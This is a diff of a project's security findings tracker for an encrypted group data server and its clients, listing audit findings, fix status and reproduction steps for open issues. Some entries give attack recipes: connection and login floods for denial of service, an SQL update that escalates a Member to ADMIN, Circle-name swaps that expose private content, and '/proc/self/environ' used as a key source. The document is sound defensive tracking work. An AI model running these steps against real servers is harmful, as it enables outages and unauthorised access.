+| DATA3-2 / BLACKBOX3-4 | Low | Fixed (4afcf2c6) | Backend | - | A conflict (or any unexpected failure) of the upload endpoint is answered 500 by Quarkus, not with the EDS answer | eds-core/.../services/DataService.java (uploadContent cast); CommonService.java (runRequest) |
+| DATA3-3 | Low | Fixed (d106c886) | Backend | - | A system Administrator who is demoted while a Circle request waits for the Circle lock still completes it | eds-core/.../managers/ProcessCircleManager.java, ProcessTrusteeManager.java (stillAdministrator) |
+| RUNE3-1 | Medium | Fixed (90aad708) | Rune | - | A chat reaction named like an Object property (constructor, __proto__, toString) empties the room's chat for every Member | eds-quarkus/src/main/webui/src/chat.ts (reactionsOf); reactions.ts |
+| RUNE3-2 | Medium | Fixed (90aad708, 882e9841) | Rune | - | Entries of a Member with the right kind but the wrong shape break the chat and the plans pane for everyone | eds-quarkus/src/main/webui/src/features/features.ts (decodeEntry); chat.ts; plans-pane.ts; dom.ts |
+| RUNE3-3 | Low | Fixed (e2b0a6e5) | Rune | - | An opened invitation link stays in the browser's history database with its token (and a chamber's invite secret) | eds-quarkus/src/main/webui/src/invitation.ts (takeInvitationFromLocation); main.ts |
+| RUNE3-4 | Low | Fixed (e2b0a6e5) | Rune | - | Joining logs you out of that account: the earlier account's session is only dropped from the tab and stays valid on the stone | eds-quarkus/src/main/webui/src/components/accept.ts; account.ts; session.ts |
+| RUNE3-5 | Low | Partly (bc4f9a69); rest: AUTHZ4-8 | Rune | Fix if cheap | The account recovery code goes to the system clipboard with Copy and is never cleared; selecting it on open may fill the primary selection | eds-quarkus/src/main/webui/src/components/recovery-code-dialog.ts; keys-dialog.ts |
+| RUNE3-6 | Info | Fixed (2b0b2feb) | Rune | - | The browser flows of the account recovery code were never run: the project's click test stops at its first step since c9d08bc1 | eds-quarkus/src/main/webui/scripts/click/click.ts |
+| RUNE3-7 | Info | Fixed (e2b0a6e5) | Rune | - | When the login after an accepted invitation fails, the retry says the invitation is no longer valid and a chamber's invite secret is dropped | eds-quarkus/src/main/webui/src/account.ts (acceptInvitation); components/accept.ts |
+| RUNE3-8 | Info | Fixed (18daae8e) | Rune | - | No client can use, remove or replace an account recovery code, while SECURITY.md and Rune's About dialog say the Member can | eds-quarkus/src/main/webui/src; eds-cli; accessories/design/SECURITY.md |
+| OPS3-2 | Low | Partly (e96ce24a); rest: OPS4-5 | Ops | Accept | FitNesse's replace responder writes pages without authentication despite the secure-write marks; COMMAND_PATTERN injection survives the lock-down | eds.sh (fitnesse start); eds-testing/FitNesseRoot properties; RUNNING.md |
+| OPS3-3 | Low | Fixed (7a1f7b34) | Tolk | - | TOLK_PASSPHRASE_FILE and a file: MasterKey next source are read whatever their mode, with no warning | eds-cli/internal/service/access.go (ContainerPassphrase) |
+| BLACKBOX3-3 | Low | Fixed (c03b7113) | Backend | - | A display name can be empty to the eye (Hangul filler, blank Braille, CGJ), against never empty | eds-api/.../requests/AbstractRequest.java (checkValidDisplayName) |
+| BLACKBOX3-5 | Low | Partly (443e12de); rest: AUTHZ4-5 | Backend | Fix if cheap | The passphrase floor counts invisible characters and lets keyboard zig-zags through | eds-core/.../jce/EntropyVerifier.java; RUNNING.md (passphrase floor) |
+| BLACKBOX3-6 | Low | Fixed (1f798093, 469d6148) | Backend | - | The account name column is not sealed: a database writer shows any Member under another account name, also the Stone Administrator's | eds-core/.../model/entities/MemberEntity.java (seal); SECURITY.md |
+| BLACKBOX3-7 | Low | Partly (69da6e0b); rest: BLACKBOX4-3 | Backend | Accept | The claim of a fresh stone accepts a world-readable system file (e.g. /etc/os-release) as its MasterKey source | eds-core/.../managers/MasterKeyManager.java (claim path); jce/MasterKeyFileMode.java |
+| BLACKBOX3-8 | Info | Fixed (469d6148) | Backend | - | The API description still names the built-in Member admin as the Stone Administrator | eds-core/.../services/openapi/overview.md; openapi.json info.description |
+| BLACKBOX3-9 | Info | Fixed (efc3fc19, 572d3580) | Backend | - | eds.cors.value takes *, null and free text without a check | eds-core/.../managers/SettingManager.java; model/Origins.java; services/OriginFilter.java |
+| AUTHZ4-2 | Medium | Accepted (small groups: needs a hostile Member writing entries by hand) | Rune | Accept | A WRITE Member adds calendar entries for other people and room-wide days off: the stone checks only the kind, Rune places every entry by the people named in it | webui/src/features/calendar-kinds.ts; components/calendar-pane.ts:861-917; FeatureManager.java:389-395 |
+| AUTHZ4-3 | Low | Open (parked fix) | Backend | Fix if cheap | Invitation acceptance through any endpoint but updateMember skips all field validation: bidi/NUL display names, unchecked public keys, oversized vaults | ProcessMemberManager.java:124-130; eds-api/.../requests/ProcessMemberRequest.java:404-441 |
+| AUTHZ4-4 | Low | Open (parked fix) | Backend | Fix if cheap | A name given with a Unicode space takes a fresh turn of the login delay, then waits for the account's turn while holding a passphrase place | AbstractManager.java:251-255, 1374-1385; LoginDelay.java:299-301 |
+| AUTHZ4-5 / BLACKBOX4-2 | Medium | Open (parked fix) | Backend | Fix if cheap | The passphrase estimator is defeated by one separator between the symbols: "q w e r t y u i o p", "p a s s w o r d 1" pass the 64-bit floor | eds-core/.../jce/EntropyVerifier.java:336-448; eds-cli/internal/strength/strength.go:227-281 |
+| AUTHZ4-6 / OPS4-6 | Low | Accepted (small groups: tooling only, exotic marks) | Tolk | Accept | Tolk's estimator port and the stone disagree on marks added in Unicode 16 | EntropyVerifier.java:722-737; eds-cli/internal/strength/strength.go:586-611 |
+| AUTHZ4-7 | Low | Open (parked fix) | Backend | Fix if cheap | Account names still accept combining marks which render as nothing, and unbounded alternating stacks of marks (AUTHZ3-2 fix partial) | eds-api/.../common/NameRule.java:84-91, isAccountMark |
+| AUTHZ4-8 / RUNE4-3 | Low | Open (parked fix) | Rune | Fix if cheap | Rune's clearing of a copied recovery code can fail silently and wipes unrelated clipboard content | webui/src/secret-clipboard.ts clear; components/recovery-code-dialog.ts |
+| AUTHZ4-9 | Low | Open (parked fix) | Tolk | Owner decision | Tolk reads a group- or world-readable TOLK_PASSPHRASE_FILE with only a warning | eds-cli/internal/service/access.go:106-137 |
+| AUTHZ4-10 | Info | Open (parked fix) | Backend | Owner decision | Dense scripts (CJK) are refused below 15 code points regardless of their entropy | EntropyVerifier.java:367, 650-663 |
+| CRYPTO4-2 / BLACKBOX4-11 | Info | Open (parked fix) | Docs | Fix if cheap | The docs still say that display names and avatars are not sealed, and RUNNING.md's list of sealed columns misses the names | accessories/design/SECURITY.md:1750; RUNNING.md:328-329 |
+| CRYPTO4-3 | Info | Open (parked fix) | Backend | Fix if cheap | The login operation text still says any request with an account name and a passphrase claims a fresh stone | eds-core/.../openapi/operations/members.md:81; eds-api/.../openapi.json:8467 |
+| HTTP4-1 | High | Open (parked fix) | Backend | Fix if cheap | One anonymous source fills the heap budget of the request bodies, and every login and JSON request of everybody else gets 503 for minutes | eds-quarkus/.../BodyReceiver.java:96-124, 243-271; BodyGate.java take |
+| HTTP4-2 / NEW-8 | High | Open (parked fix) | Backend | Fix if cheap | Behind a proxy which isn't trusted (the new default), one client keeps the 32 body places of all clients with ~3 one-byte bodies a second | BodyReceiver.java:92-96; BodyGate.java start; SourceFilter/TrustedProxies; stone Caddy template |
+| HTTP4-3 / OPS4-2 | Medium | Partly (e42c5585, 6cdf603a); rest: see details | Ops | Accept | The nginx template spools any anonymous body up to 1100 MB to disk before the stone refuses it at 16 MiB | accessories/podman/stone helpProxy (nginx server block) |
+| HTTP4-4 / BLACKBOX4-1 | Medium | Open (parked fix) | Backend | Fix if cheap | The fair share of stream places is defeated by spreading the places over sources: one place per address keeps everybody else out | eds-core/.../stream/StreamLimit.java:253-266, 330-345 fairShare; TrustedProxies key |
+| HTTP4-5 | Low | Open (parked fix) | Backend | Fix if cheap | Every aborted, too slow or revoked download is logged as an ERROR with a full stack trace and a reference | eds-core/.../services/FailureMapper.java:66-69; CommonService.java:206-208 |
+| HTTP4-6 / DATA4-5 / BLACKBOX4-5 | Low | Open (parked fix) | Backend | Fix if cheap | An upload whose place is revoked is answered "406 VERIFICATION_WARNING: The upload failed and was rolled back: null" | eds-core/.../managers/UploadDataManager.java:263-265, 334-341 |
+| HTTP4-7 / BLACKBOX4-10 | Low | Open (parked fix) | Backend | Fix if cheap | The answers of the body reception and of failures don't match the contract (408/411 with returnCode 406, no 408/411/413/503 in openapi, raw constraint violation) | BodyReceiver.java:268-269; BodyLimit.java:165-167; FailureMapper; openapi.json |
+| HTTP4-8 | Info | Accepted (small groups: TLS configuration, parked) | Ops | Accept | TLS 1.2 still offers CBC suites with SHA-1 MACs | eds-quarkus/src/main/resources/application.properties (no cipher-suites) |
+| DATA4-1 | Low | Open (parked fix) | Backend | Fix if cheap | An upload which runs across the end of a Circle Secret rotation deadlocks with it, and the upload is lost | eds-core/.../managers/RotationManager.java:269-296; UploadDataManager.java:139-207 |
+| DATA4-2 | Medium | Open (parked fix) | Backend | Fix if cheap | Any Member can block every passphrase login of the stone for a minute at a time (own Member row held FOR SHARE while a delete of a Circle waits) | ProcessCircleManager.java:358-367; CommonDao.java:453-465, 1060-1086 beginAttempt |
+| DATA4-3 | Low | Accepted (small groups: two administrators deleting each other; nothing lost) | Backend | Accept | Two administrators who delete each other deadlock; the Stone Administrator's deletion is the one rolled back | eds-core/.../managers/ProcessMemberManager.java:907-932 processDeleteAsAdmin |
+| DATA4-4 | Medium | Fixed (96ff101f, 540b6fd9) | Backend | - | A WRITE Member can move a Data Object under any non-folder (another's object or thumbnail, an entry): objects hidden, target undeletable, "try again shortly" for ever | eds-core/.../managers/ProcessDataManager.java:554-568 checkFolder |
+| DATA4-6 | Info | Open (parked fix) | Backend | Fix if cheap | ClaimWatch never forgets a refused claim; after 1000 distinct ones a new hold of a claim is not watched | eds-core/.../peers/ClaimWatch.java:96-110 refused |
+| RUNE4-1 | Medium | Accepted (small groups: hostile Member needed) | Rune | Accept | Repeating calendar events written by one Member freeze every Member's Rune for tens of seconds after each login, every 30 minutes and after each change | webui/src/features/calendar.ts:116-133, 580-621; reminders.ts:56-124 |
+| RUNE4-4 | Info | Open (parked fix) | Rune | Fix if cheap | Forgot your passphrase: when the login after a successful recovery fails, Rune shows a raw error and a second press says the code is wrong | webui/src/account.ts:196-215; components/account-recovery-dialog.ts:47-65 |
+| RUNE4-5 | Info | Open (parked fix) | Rune | Fix if cheap | Rune's mirror of the name rule mangles names the stone takes (emoji sequences) and depends on the browser's Unicode version | webui/src/e2e/name-rules.ts:27-45; components/plans-pane.ts:73 |
+| RUNE4-6 | Info | Open (parked fix) | Rune | Fix if cheap | Plans written by Tolk which Rune's new form checks show as damaged | webui/src/features/shapes.ts:37-48; eds-cli/internal/commands/plan.go:112-128, 412-415 |
+| RUNE4-7 | Low | Accepted (small groups: hostile Member needed) | Rune | Accept | The location pane reads every track entry of the last day, and a READ Member can add them without limit | webui/src/components/location-pane.ts:72-73; features/declarations/location.json |
+| RUNE4-8 | Info | Open (parked fix) | Rune | Fix if cheap | The invitation dialog says the link expires after 7 days, whatever the stone's setting | webui/src/components/invite-dialog.ts:79 |
+| OPS4-1 | Medium | Fixed (534ff66c, 53e543f0) | Ops | - | stone/eds.sh masterkey load\|rotate send the MasterKey secret, the Stone Administrator's passphrase and the claim code through the environment's HTTP proxy | accessories/podman/stone:1696, 1735; eds.sh:372, 1257, 1292; RUNNING.md curl examples |
+| OPS4-3 | Medium | Partly (fa5e8549, aa4c4c1d); rest: TOPIC6-6 | Ops | Accept | stone help masterkey tells every stone to run masterkey generate --next; each gets a different next MasterKey and all but one lock at the take-over | accessories/podman/stone:601-611 helpMasterKey; MasterKey.java:832 "loads it: try again" |
+| OPS4-4 | Low | Accepted (small groups: operations, parked) | Ops | Accept | stone check reports [OK] for trusted-proxy lists which trust everybody or every process of the host (0.0.0.0/0, ::/0, ::ffff:127.0.0.1, own address) | accessories/podman/stone:1179-1204 trustsThisHost; SourceFilter start warning |
+| OPS4-5 | Low | Accepted (small groups: developer tooling only) | Ops | Accept | FitNesse's saveAccount responder writes a password file into eds-testing/ without the login; the lock-down list and eds.sh's check don't cover it | eds-testing/plugins.properties:9; eds.sh:1092 |
+| OPS4-7 | Info | Accepted (small groups: operations, parked) | Ops | Accept | The scripts strip every blank from an operator-chosen claim code; the stone trims only, so a code with an inner space can't be claimed with masterkey load | accessories/podman/stone:1685; eds.sh:1247; ClaimCode.java:253 |
+| OPS4-8 | Info | Open (parked fix) | Docs | Fix if cheap | RUNNING.md's Encrypting in the Client walk-through fails: the stone refuses a PEM public key | RUNNING.md:1551-1600; ProcessMemberRequest.java:457 |
+| OPS4-9 | Info | Open (parked fix) | Docs | Fix if cheap | Docs not following the round-3 changes: Rune's account recovery "still to come", the claim banner "kept in memory only" | RUNNING.md:446-450, 767; ClaimCode.java:197 |
+| OPS4-10 | Info | Accepted (small groups: build tooling, parked) | Ops | Accept | The image build can't work offline: --no-cache and apk upgrade --no-cache need the Alpine mirrors, and nothing says so | eds.sh:311; accessories/podman/Containerfile:35 |
+| OPS4-11 | Info | Accepted (small groups: build tooling only) | Ops | Accept | The CVE suppressions of .grype.yaml no longer match anything, so they can't be told from live ones | .grype.yaml |
+| BLACKBOX4-3 | Low | Accepted (small groups: only the operator with the claim code names the source) | Backend | Accept | The claim accepts file:///proc/self/environ as the MasterKey source: the key is the stone's environment | eds-core/.../jce/MasterKeyFileMode.java:61-113; MasterKeyManager claim path |
+| BLACKBOX4-4 | Low | Open (parked fix) | Backend | Fix if cheap | A concurrency failure without an SQL state becomes a 500 (NullPointerException in CommonDao.refusal) instead of the busy answer | eds-core/.../model/CommonDao.java:167, 216-226 |
+| BLACKBOX4-6 | Low | Open (parked fix) | Backend | Fix if cheap | Circle, entry, data and status-key names take other spaces and double spaces inside: unique Circle names have look-alikes | eds-api/.../common/NameRule.java:56, 79, 200 |
+| BLACKBOX4-7 | Low | Open (parked fix) | Backend | Owner decision | The name admin, kept for the Stone Administrator, is taken by look-alikes (Cyrillic, fullwidth), also through an invitation | ProcessMemberManager reserved-name check (create, invite, rename) |
+| BLACKBOX4-9 | Low | Accepted (small groups: sustained outside attacker, temporary; no header deadline in Vert.x) | Backend | Accept | Request headers have no deadline: a trickled header keeps a connection for ever | HTTP layer settings (EDS_HTTP_IDLE_TIMEOUT); eds-quarkus/.../BodyReceiver.java |
+| BLACKBOX4-12 | Info | Open (parked fix) | Backend | Fix if cheap | Misleading MasterKey replacement log lines and ERROR lines for client hang-ups | MasterKeyManager start messages; CommonService "A request which no endpoint answered failed" |
+| TOPIC1-1 | Low | Partly (540b6fd9); rest: see details | Backend | Fix if cheap | The contract of updateData doesn't say that a target which isn't a folder (or is a feature folder) is refused | eds-core/.../openapi/operations/data.md:23-37; eds-api/.../requests/ProcessDataRequest.java:123 |
+| TOPIC1-2 | Info | Partly (540b6fd9); rest: see details | Backend | Fix if cheap | A missing target answers differently on update than on add, copy and move, and differently from a non-folder target | eds-core/.../managers/ProcessDataManager.java:555-562 (checkFolder) vs :437-441 (findParent) |
+| TOPIC1-3 | Info | Fixed (540b6fd9) | Tolk | - | Tolk's fake stone still accepts a non-folder target on PUT data/* | eds-cli/internal/fakestone/fakestone.go:563-580 |
+| TOPIC1-4 | Info | Accepted | Backend | Accept | The other parts of DATA4-4's suggested fix are not in this change (existing bad rows, 23503 answered as retry) | eds-core/.../services/ConflictFailures.java:44; no sanity check for rows under a non-folder |
+| T2-1 | Low | Open | Tolk | Owner decision | Tolk sends the passphrase in clear through the proxy of the environment to a plain-http stone that is not on loopback | eds-cli/internal/client/client.go:66-69; eds-cli/internal/ws/ws.go:202-250 |
+| T2-2 | Low | Partly (53e543f0); rest: see details | Ops | Accept | ScriptsProxyTest checks four fixed files and narrow URL forms, and does not check the value of --noproxy | eds-core/src/test/.../ScriptsProxyTest.java:44-64 |
+| T2-3 | Info | Fixed (53e543f0) | Docs | - | The new RUNNING.md paragraph says more than is true, and gives the wrong reason for -q | RUNNING.md:1349-1352 |
+| T3-1 | Low | Accepted | Backend | Accept | A Session whose lookup checksum was made with the old MasterKey but whose crypto was sealed with the new one is not ended | eds-core/.../model/CommonDao.java:1028 (removeSessionsNotSealedWith); managers/ProcessMemberManager.java:488,496 |
+| T3-2 | Info | Fixed (bad81ed0) | Backend | - | The new test uses an interleaving that can't happen in production and leaves out the one that does | eds-core/src/test/.../MasterKeyRotationTest.java:519-540 |
+| T3-3 | Info | Fixed (bad81ed0) | Docs | - | The changed documents describe when the Session ends inaccurately | RUNNING.md:294-295; accessories/design/SECURITY.md:1224-1225; PLAN.md:3920-3928,3975 |
+| T5-1 | Medium | Partly (6cdf603a); rest: HTTP4-2 | Backend | Fix if cheap | The upload location matches any method and encoded/dot-segment paths: anonymous slow bodies bypass nginx's buffering and fill the stone's per-source body slots | accessories/podman/stone:681-736 (Caddy @upload, nginx content location); RUNNING.md:1039-1048 |
+| T5-2 | Low | Fixed (6cdf603a) | Ops | - | The proxies' 17 MiB is fixed, the stone's limit is not: raising eds.data.max.inline.size breaks requests at the proxy, and the texts say the stone refuses at 16 MiB | accessories/podman/stone:666-722; RUNNING.md:1015-1050; eds-core/.../services/BodyCounter.java:97-102 |
+| T5-3 | Info | Fixed (6cdf603a) | Ops | - | The stone takes PUT .../content/ (trailing slash) as the upload, the proxies don't | eds-quarkus/.../BodyLimit.java (UPLOAD content/?) vs accessories/podman/stone:681,729; RUNNING.md:1039 |
+| T5-4 | Info | Fixed (6cdf603a) | Ops | - | Caddy's MB is decimal: 17MB is 16.2 MiB, 1100MB is 1049 MiB; the texts say 17 MiB | accessories/podman/stone:687,695; RUNNING.md:1042,1050 |
+| T5-5 | Info | Fixed (6cdf603a) | Ops | - | ProxyTemplatesTest checks the script only, not RUNNING.md, and not methods | eds-core/src/test/.../ProxyTemplatesTest.java |
+| TOPIC6-1 | Medium | Fixed (aa4c4c1d) | Ops | - | masterkey rotate on a stone without the file still says 'make it with generate --next', which is the old failure | accessories/podman/stone:1756-1758 (rotateMasterKey); eds.sh:1279-1281 |
+| TOPIC6-2 | Low | Fixed (aa4c4c1d) | Ops | - | The texts do not say how the file travels between hosts, or that copies made on the way must be destroyed | accessories/podman/stone:602-606,1656-1659; RUNNING.md:272-274 |
+| TOPIC6-3 | Low | Partly (aa4c4c1d); rest: NEW-10 | Ops | Accept | 'readable only by its user' does not give the mode or the owner the container needs | accessories/podman/stone:604,1339-1340; RUNNING.md:272-274; MasterKeyManager.java:269-281 |
+| TOPIC6-4 | Low | Fixed (aa4c4c1d) | Ops | - | generate --next on an existing file allows --force 'if no stone was started with it', which is wrong once the file has been copied | accessories/podman/stone:1640; eds.sh:1176 |
+| TOPIC6-5 | Low | Fixed (aa4c4c1d) | Ops | - | The other texts on the replacement do not say 'the same' source; the multi-stone section names only the current secret | RUNNING.md:97,975-981,1172-1181; accessories/podman/stone:279-281,487-488; eds.sh:122-124,1184-1186 |
+| TOPIC6-6 | Info | Accepted (small groups: several stones on one database, operations, parked) | Ops | Accept | Nothing tells the operator early that a stone has a different next source | accessories/podman/stone:1175-1181 (stone check); MasterKeyManager.java:365-370 (refreshVersions); StatusManager.java:286-287 |
+| TOPIC6-7 | Low | Fixed (aa4c4c1d) | Ops | - | The test catches the old text, but one assertion depends on line wrapping, and the remaining wrong message is not covered | eds-core/src/test/.../MasterKeyReplacementTextsTest.java:42-53 |
+| TOPIC6-8 | Info | Fixed (aa4c4c1d) | Ops | - | Help layout: the path line is out of alignment, and lines run past 80 columns with -i | accessories/podman/stone:608-609 |
+| NEW-1 | Medium | Fixed (43783696, bad81ed0) | Backend | - | MasterKeyRotationIT: a Session which a login sealed with the old MasterKey behind the take-over outlived the retirement | eds-core/.../managers/MasterKeyRotationManager.java:404-420 (retire); model/CommonDao.java:1028 |
+| NEW-2 | Low | Open | Backend | Fix if cheap | Upper-case external ids pass the request pattern, but lookups are case-sensitive: an existing folder is 'not found' | eds-api/.../common/Constants.java:73 (ID_PATTERN_REGEX allows A-F) |
+| NEW-3 | Low | Open | Tolk | Fix if cheap | tolk mv with a new name sends a move and then a separate rename: not atomic | eds-cli/internal/commands/files.go:375-398 |
+| NEW-5 | Low | Accepted (small groups: operations, parked) | Ops | Accept | The stone script's apiUrl with an IPv6 bind address builds an invalid URL (no brackets) | accessories/podman/stone:150-164 (bindAddress, localAddress, apiUrl) |
+| NEW-6 | Low | Accepted (small groups: several stones on one database during a MasterKey replacement; nothing lost) | Backend | Accept | An invitation issued behind the flip on a stone that has not switched keeps an old-version HMAC salt: the invitee can't join and the name is blocked for 7 days | eds-core/.../managers/ProcessMemberManager.java:329; MasterKeyRotationManager.java:404-420 (retire) |
+| NEW-7 | Low | Open | Backend | Fix if cheap | Values sealed by request paths behind the flip are covered only up to the retire commit: one which commits >90 s after the flip stays unreadable | MasterKeyRotationManager.java:404-420 (retire); members salt/private_key/recovery_key, trustee/invitation circle_key, row seals |
+| NEW-10 | Low | Accepted (small groups: operations, parked) | Ops | Accept | stone check does not test the owner of masterkey.next: a copy owned by another user is unreadable in the container and the stone runs without a next source | accessories/podman/stone:1188-1193 (check); eds-core/.../managers/MasterKeyManager.java:269-281 |
 
 ## Owner decisions waiting
 
@@ -318,7 +371,7 @@ Nothing here is decided; until the owner decides, the safest minimal behaviour s
 - One row which fails its seal holds off the MasterKey take-over until it is repaired (R2-DATA-8; the round-3 reviewers called it as designed).
 
 **Design work waiting** (from the backlog, each its own topic)
-- The body-slot design (HTTP4-1, HTTP4-2): the parked F1 variant is reviewed.
+- The body-slot design (HTTP4-1, HTTP4-2): the parked F1 variant is reviewed; proposed instead (2026-12-02): the simpler topic "Simple source-independent limits on slow bodies and downloads" (Summary).
 - Early detection of a next MasterKey source which differs from the database's (TOPIC6-6) and the owner of `masterkey.next` in `stone check` (NEW-10).
 - Values written behind the take-over by request paths (NEW-6, NEW-7).
 - The skeleton migration of existing stones (parked: an operator restart with `EDS_RESEAL_ON_START`; automatic?).
@@ -363,12 +416,70 @@ Documented limits, not defects; each is written in the document named, and the r
 
 ## Details
 
-Only the rows which are not Fixed. Each says how to reproduce it, what closes it and whether it waits for the owner.
+Only the rows which are not Fixed, the `Blocks` rows first. Each says how to reproduce it, what closes it, whether it waits for the owner, its scope and its relevance for 2.0.
+
+### DATA-3: Roles, trust levels and settings are not authenticated in the database: a user with write access promotes themselves without any key
+
+- Severity: Low; CONFIRMED
+- Status: Partly (f9ed7aa8, 1a6f9dea, 505c7823, 4886af52, 1f798093); rest: CRYPTO4-1. round-2 broken (R2-CRYPTO-1, R2-CRYPTO-2, R2-CRYPTO-3, R2-DATA-2, R2-DATA-3, R2-DATA-4), held round 3; round-3 BLACKBOX3-6 (names unsealed) fixed 1f798093, held round 4; round-4 CRYPTO4-1: Circle and Data Object names not sealed (open)
+- Scope: Backend
+- Relevance: Blocks: left: Circle names unsealed (CRYPTO4-1), which lets a database writer redirect private content undetected; closed with CRYPTO4-1
+- Where: eds-schema.sql (eds_trustees.trust_level, eds_members.member_role, eds_settings), row seals (RowSeal)
+- Reproduction: update eds_trustees set trust_level='ADMIN' for a READ Member with SQL; that Member's rotateCircle and addTrustee {alice, ADMIN} then succeed.
+- To close it: Seal Circle and Data Object names (CRYPTO4-1)
+- Fix reviewed on iteration/round-2: 61d72185 (F3; combined tree RED)
+
+### DATA-6: Data encrypted just as a rotation starts: the Trustee is unwrapped before the Circle lock, so content may be sealed under a secret being replaced
+
+- Severity: Low; SUSPECTED
+- Status: Open (parked fix). Not verified in detail: pinned for analysis in this file; 00ae132a re-checks the trust level under the lock, not the key row (FeatureManager.circleSecret re-reads it, the data managers were not seen to); no later report re-attacked it
+- Scope: Backend
+- Relevance: Blocks: a rare race in normal use (an upload or entry during a Circle Secret rotation) may store content under the retiring secret: permanent unreadability (SUSPECTED: prove it with a race test first)
+- Where: managers/MediaManager.java, ProcessDataManager.java, UploadDataManager.java
+- Reproduction: A request unwraps K1 from its Trustee row, a rotation then re-wraps to K2 under the lock, and the request stores new content under K1.
+- To close it: Re-read the Trustee's key row under the Circle lock before encrypting (as FeatureManager.circleSecret does) and add a deterministic race test
+- Fix reviewed on iteration/round-2: 58710626 (related: an upload re-reads its Trustee row after its content rows and holds the secret it wrote with; F3; combined tree RED)
+
+### AUTHZ4-1: A Trustee row added while the Member rotates their keys is wrapped to the old keys: the Circle stays unreadable and every later key rotation fails
+
+- Severity: Medium; CONFIRMED; caused by independent (missed by the lock-order pass of d106c886)
+- Status: Open (parked fix). round-4 fix only on iteration/round-2 (58710626); feature/refactor has no Member hold before the Circle lock in addTrustee
+- Scope: Backend
+- Relevance: Blocks: a Circle becomes permanently unreadable for the Member, and every later key rotation fails, from a race in normal use (adding a Trustee while that Member rotates keys)
+- Where: eds-core/.../managers/ProcessTrusteeManager.java:100-124; ProcessMemberManager.java:718-751 rekeyMember
+- Reproduction: Carol runs POST /members/rotateKeys; 0.4 s into it alice (Circle ADMIN) adds carol as Trustee; carol's read of the Circle and every later rotateKeys answer 591.
+- To close it: Hold the target Member row FOR SHARE before the Circle lock in addTrustee/addToCircle/createCircle-for-owner, or let rekeyMember re-read the Trustee rows after the Circle locks
+- Fix reviewed on iteration/round-2: 58710626 (F3 review: closed, 24 timed races held)
+
+### CRYPTO4-1: Circle names (and Data Object names) are not sealed: a database writer swaps two Circle names and a Member posts private content into the other Circle
+
+- Severity: Low; CONFIRMED
+- Status: Open (parked fix). code at feature/refactor: CircleEntity.sealFields covers external id and rotate due only
+- Scope: Backend
+- Relevance: Blocks: a database writer (the server admin) swaps Circle names undetected, and Members post private content into a Circle the admin is in: plaintext for the admin
+- Where: eds-core/.../model/entities/CircleEntity.java:150-154; MetadataEntity (no seal)
+- Reproduction: As database writer swap the names of bob-room and work-with-carol; bob adds diary.txt to "bob-room" and carol reads it, no integrity error.
+- To close it: Cover eds_circles.name and avatar in the Circle seal; seal Data Object names or state why not
+- Fix reviewed on iteration/round-2: 61d72185 (F3 review: closed, swaps give 592)
+
+### RUNE4-2: In a chamber, the "passed on and not kept" positions cross the stone as plain JSON, and Rune doesn't say so
+
+- Severity: Medium; CONFIRMED
+- Status: Open (parked fix). round-4 change only on iteration/round-2 (d0b7ecbd: notice only, no encryption)
+- Scope: Rune
+- Relevance: Blocks: in a chamber the positions cross the stone in clear: the server admin (or the TLS proxy) reads plaintext the chamber promises to hide; seal them as call signals are, or don't relay them in a chamber; also an owner question
+- Where: webui/src/features/reporter.ts:76-82; components/location-pane.ts:84-94, 167
+- Reproduction: A chamber Member chooses passing positions; a second socket records the stone relaying SIGNAL location {"lat":..,"lon":..} in plain text.
+- To close it: Seal the signal in a chamber as calls do; until then hide the passing choice or show the notice
+- Owner decision: encrypt chamber positions like call signals? (the owner backlog)
+- Fix reviewed on iteration/round-2: d0b7ecbd, 88b1093b (notice only; F4-7 Tolk notice order fixed by 88b1093b)
 
 ### AVAIL-1: Any Member can starve the whole stone with slow-reading downloads (DB pool and workers held by streaming)
 
 - Severity: High; CONFIRMED
 - Status: Partly (95e790fe, 974b6000, 3e24b752, 996f91e0); rest: HTTP4-4. round-2 re-attack broken (R2-HTTP-1 uploads, R2-HTTP-2 slow readers); round-3 HTTP3-1/HTTP3-2 fixed by 996f91e0/3e24b752; round-4 re-attack partly: spreading places over sources keeps everyone out, HTTP4-4 (and BLACKBOX4-1)
+- Scope: Backend
+- Relevance: Fix if cheap: temporary denial of service by a Member, no data loss; rest (HTTP4-4) closes with the topic 'Simple source-independent limits on slow bodies and downloads'
 - Where: GET /api/v1/data/{id}/content: eds-core/.../services/DataService.java, stream/ContentStreamer, StreamLimit
 - Reproduction: Log in, open ~60 connections with GET /api/v1/data/<id>/content and read nothing; login and fetchCircles then answer 594 "Unable to acquire JDBC Connection".
 - To close it: Share stream places by Member across the stone (not by source first) so many addresses cannot hold every place
@@ -379,6 +490,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Medium; CONFIRMED
 - Status: Partly (29a3af17, ef28b7c4); rest: AUTHZ4-4; one source behind an untrusted proxy (owner decision). code: PassphraseLimit shares places by RequestSource; but behind a proxy all clients are one source (R2-OPS-1; HTTP3-3 for `local`; ef28b7c4 now trusts no proxy by default), and a Unicode-space name variant holds a place while it waits for the delay (AUTHZ4-4); many sources stay a documented botnet case
+- Scope: Backend
+- Relevance: Fix if cheap: temporary denial of service by an outside flood, no data loss; the topic 'Simple source-independent limits on slow bodies and downloads' bounds the places held, AUTHZ4-4 is its own cheap fix; the trusted-proxy default stays an owner decision
 - Where: eds-core/.../jce/PassphraseLimit.java, AbstractManager.verifyRequest/unknownAccount, POST /members/login
 - Reproduction: 40-150 threads loop POST /members/login with an unknown name and a wrong passphrase; the real administrator's logins get 503 SERVICE_BUSY about half the time.
 - To close it: A precise trusted-proxy mechanism (Unix socket or secret header) so proxied clients are separate sources; admit the canonical name before taking a place (AUTHZ4-4); require a proxy rate limit in the docs
@@ -388,6 +501,8 @@ Only the rows which are not Fixed. Each says how to reproduce it, what closes it
 
 - Severity: Medium; CONFIRMED
 - Status: Partly (29a3af17, 5c45a011); rest: R2-HTTP-6. code: 8 waiting sockets per source, 5 s AUTH deadline; round-2 R2-HTTP-6 (many sources holding one each) fixed 5c45a011, round-3 re-attack partly held: ~10,000 connects/s from 256 sources still evict some real AUTHs (no new id)
+- Scope: Backend
+- Relevance: Fix if cheap: temporary denial of the live channel by an outside flood, no data loss; with the topic 'Simple source-independent limits on slow bodies and downloads': one stone-wide cap of pre-AUTH sockets with the 5 s AUTH deadline, no per-source share
 - Where: eds-core/.../socket/SocketHub.java (MAX_WAITING_FOR_AUTH, PreAuthSlots), SocketEndpoint.java
 - Reproduction: Open 300 WebSockets to /api/v1/socket and send nothing (re-open when dropped); a real client's AUTH is closed 1013 "Too many connections wait for AUTH".
 - To close it: Authenticate during the upgrade (short-lived ticket in the URL or subprotocol) so unauthenticated sockets never take a place
